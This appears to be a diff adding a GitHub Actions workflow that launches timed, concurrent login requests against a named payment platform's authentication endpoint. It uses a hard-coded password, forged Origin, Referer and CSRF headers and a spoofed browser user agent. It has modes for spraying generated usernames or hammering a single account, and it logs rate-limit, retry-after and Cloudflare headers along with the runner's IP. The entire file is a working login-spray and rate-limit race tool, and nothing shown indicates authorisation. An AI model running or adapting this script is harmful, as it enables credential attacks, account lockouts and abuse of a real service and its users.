@@ -1,0 +1,98 @@
+name: race
+on:
+  workflow_dispatch:
+    inputs:
+      mode:
+        description: mode
+        required: false
+        default: 'a'
+      n:
+        description: requests
+        required: false
+        default: '1'
+      start_at:
+        description: barrier epoch
+        required: false
+        default: '0'
+      user:
+        description: fixed user
+        required: false
+        default: ''
+      prefix:
+        description: user prefix
+        required: false
+        default: ''
+      tag:
+        description: job tag
+        required: false
+        default: job
+permissions:
+  contents: read
+jobs:
+  race:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: fire
+        env:
+          MODE: ${{ inputs.mode }}
+          N: ${{ inputs.n }}
+          START_AT: ${{ inputs.start_at }}
+          USER_NAME: ${{ inputs.user }}
+          PREFIX: ${{ inputs.prefix }}
+          TAG: ${{ inputs.tag }}
+        run: |
+          set -u
+          IP4=$(curl -s -m 15 https://api.ipify.org || true)
+          echo "TAG=${TAG}"
+          echo "IP4=${IP4}"
+          echo "BOOT_EPOCH=$(date +%s.%N)"
+          if [ "${START_AT}" != "0" ] && [ -n "${START_AT}" ]; then
+            python3 -c 'import sys,time; d=float(sys.argv[1])-time.time(); time.sleep(d) if d>0 else None' "${START_AT}"
+          fi
+          echo "FIRE_EPOCH=$(date +%s.%N)"
+          W=$(mktemp -d)
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          PW='Pg7vR2mQ9x'
+          fire() {
+            local i="$1" uname="$2" hf="$W/h.$i" bf="$W/b.$i" t0 t1 st tt ttfb ra ra2 rem lim rst cf sc body
+            t0=$(date +%s.%N)
+            read -r st tt ttfb <<< "$(curl -s -m 40 -D "$hf" -o "$bf" -w '%{http_code} %{time_total} %{time_starttransfer}' \
+              -H 'Content-Type: application/json' \
+              -H 'Origin: https://dashboard.pgspay.com' \
+              -H 'Referer: https://dashboard.pgspay.com/' \
+              -H 'X-CSRF-Token: 1' \
+              -H 'Accept: application/json, text/plain, */*' \
+              -H 'Accept-Language: en-US,en;q=0.9' \
+              -H "User-Agent: ${UA}" \
+              --data-binary "{\"username\":\"${uname}\",\"password\":\"${PW}\"}" \
+              https://api.pgspay.com/auth/login 2>/dev/null || echo '000')"
+            t1=$(date +%s.%N)
+            [ -z "${st:-}" ] && st=000
+            ra=$(grep -i '^retry-after-login-spray:' "$hf" 2>/dev/null | tail -1 | tr -d '\r' | awk '{print $2}')
+            ra2=$(grep -i '^retry-after:' "$hf" 2>/dev/null | tail -1 | tr -d '\r' | awk '{print $2}')
+            rem=$(grep -i '^x-ratelimit-remaining:' "$hf" 2>/dev/null | tail -1 | tr -d '\r' | awk '{print $2}')
+            lim=$(grep -i '^x-ratelimit-limit:' "$hf" 2>/dev/null | tail -1 | tr -d '\r' | awk '{print $2}')
+            rst=$(grep -i '^x-ratelimit-reset:' "$hf" 2>/dev/null | tail -1 | tr -d '\r' | awk '{print $2}')
+            cf=$(grep -i '^cf-ray:' "$hf" 2>/dev/null | tail -1 | tr -d '\r' | awk '{print $2}')
+            sc=$(grep -ci '^set-cookie:' "$hf" || true)
+            body=$(head -c 160 "$bf" 2>/dev/null | tr '\n\r' '  ')
+            echo "L${i}|${uname}|st=${st}|tt=${tt:-}|ttfb=${ttfb:-}|t0=${t0}|t1=${t1}|rem=${rem:-}|lim=${lim:-}|rst=${rst:-}|ra=${ra:-}|ra2=${ra2:-}|cf=${cf:-}|sc=${sc}|body=${body}" > "$W/r.$i"
+          }
+          if [ "${MODE}" = "a" ]; then
+            base="${PREFIX}"
+            if [ -z "${base}" ]; then
+              base="kai.$(head -c 4 /dev/urandom | od -An -tx1 | tr -d ' \n')"
+            fi
+            echo "BASE=${base}"
+            for i in $(seq 1 "${N}"); do
+              fire "$i" "${base}${i}" &
+            done
+          else
+            for i in $(seq 1 "${N}"); do
+              fire "$i" "${USER_NAME}" &
+            done
+          fi
+          wait
+          for i in $(seq 1 "${N}"); do cat "$W/r.$i" 2>/dev/null; done
+          echo "DONE_EPOCH=$(date +%s.%N)"
